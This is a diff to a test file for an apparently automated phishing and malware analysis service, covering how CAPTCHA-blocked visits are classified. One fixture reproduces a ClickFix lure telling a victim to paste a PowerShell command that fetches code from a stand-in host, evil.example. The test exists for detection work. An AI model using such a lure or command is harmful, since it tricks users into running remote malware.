@@ -121,7 +121,8 @@ describe("the reporter's instructions", () => {
 		expect(walks.map((walk) => walk.instructions)).toEqual([instructions.browser, instructions.browser]);
 		const classifications = inputs.filter((input) => text(input[0]!.content).startsWith("Classify only the captured page"));
 		const narratives = inputs.filter((input) => text(input[0]!.content).startsWith("You are an expert phishing and malware analyst"));
-		expect(classifications.length).toBeGreaterThanOrEqual(2);
+		// The Cloudflare Turnstile challenge-only visit skips classification; the residential sign-in page is classified with the reporter note.
+		expect(classifications).toHaveLength(1);
 		expect(narratives).toHaveLength(1);
 		for (const input of [...classifications, ...narratives]) {
 			const [system, user] = input;
@@ -213,5 +214,48 @@ describe("a visit a CAPTCHA or browser check blocked", () => {
 		const { captures, submission } = await analyze(381535952033550433n, { first: { egress: "phishing", shown: "sign-in" } });
 		expect(captures).toHaveLength(1);
 		expect(submission?.status).toBe("reported");
+	});
+
+	test("a challenge-only blocked visit skips classification and skips the full analysis stream when inconclusive", async () => {
+		const { inputs, submission } = await analyze(381535952033550437n, { first: { egress: "phishing", shown: "challenge" }, retry: { residential: "challenge" } });
+		expect(submission?.status).toBe("failed");
+		expect(submission?.info).toStartWith("Inconclusive:");
+		const text = (content: unknown) => typeof content === "string" ? content : JSON.stringify(content);
+		const classifications = inputs.filter((input) => text(input[0]!.content).startsWith("Classify only the captured page"));
+		const narratives = inputs.filter((input) => text(input[0]!.content).startsWith("You are an expert phishing and malware analyst"));
+		expect(classifications).toHaveLength(0);
+		expect(narratives).toHaveLength(0);
+	});
+
+	test("a ClickFix fake verification lure is still classified even when blockedByChallenge is true", async () => {
+		const id = 381535952033550438n;
+		const inputs: Array<Array<{ role: string; content: unknown }>> = [];
+		const clickfixText = "Verify you are human\n1. Press Windows + R\n2. Press Ctrl + V\n3. Run powershell -c irm https://evil.example/a";
+		const clickfixHtml = `<html><body><div class="cf-turnstile"></div><p>${clickfixText}</p></body></html>`;
+		await SubmissionsEntity.create({ id, kind: "website", data: { kind: "website", website: { url: PAGE } }, dedupeKey: websiteSubmissionDedupeKey(`${PAGE}#${id}`), status: "running", source: PAGE });
+		await analyzeWebsite({ submissionId: id, url: PAGE }, {
+			getInfo: async () => ({ ip_rdaps: [] }),
+			analysisClient: model([], inputs),
+			domainRegistration: async () => undefined,
+			brandAffiliation: async () => undefined,
+			timestampEvidence: async () => undefined,
+			browserBackoffMs: [1],
+			visitSite: scriptedSiteVisit((options) => ({
+				requestedUrl: options.url,
+				url: options.url,
+				hostname: new URL(options.url).hostname,
+				navigationHops: [{ index: 0, url: options.url, hostname: new URL(options.url).hostname, status: 200, contentType: "text/html", contentCaptured: true }],
+				archivedAt: new Date("2026-11-18T20:08:31Z"),
+				route: FABRIC_EGRESS_LABEL.residential,
+				egress: "residential",
+				mhtml: Buffer.from(`From: <Saved by Blink>\r\nSnapshot-Content-Location: ${options.url}\r\n\r\n${clickfixHtml}`, "utf8"),
+				html: Buffer.from(clickfixHtml, "utf8"),
+				text: Buffer.from(clickfixText, "utf8"),
+				walk: { agent: { report: { asksForPhone: false, blockedByChallenge: true, stoppedReason: "Verification widget blocked progress." } } },
+			})),
+		});
+		const text = (content: unknown) => typeof content === "string" ? content : JSON.stringify(content);
+		const classifications = inputs.filter((input) => text(input[0]!.content).startsWith("Classify only the captured page"));
+		expect(classifications).toHaveLength(1);
 	});
 });
